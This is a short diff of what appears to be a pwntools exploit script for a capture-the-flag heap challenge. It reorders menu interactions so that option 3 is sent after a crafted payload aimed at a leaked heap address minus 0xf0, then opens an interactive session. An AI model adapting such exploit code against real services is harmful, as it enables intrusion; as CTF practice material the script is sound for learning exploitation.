@@ -40,7 +40,6 @@ ru(b'[ SHUTTLE HANDLE: ')
 heap = int(p.recvuntil(b' ]', drop=True), 16)
 
 sla(b'> ', b'1')
-sla(b'> ', b'3')
 sla(b'> ', b'2')
 
 load = flat(
@@ -48,5 +47,7 @@ load = flat(
     heap-0xf0
 )
 sa(b'[ FEED 64 BYTES OF PATCH DATA ]', load)
+
+sla(b'> ', b'3')
 
 p.interactive()
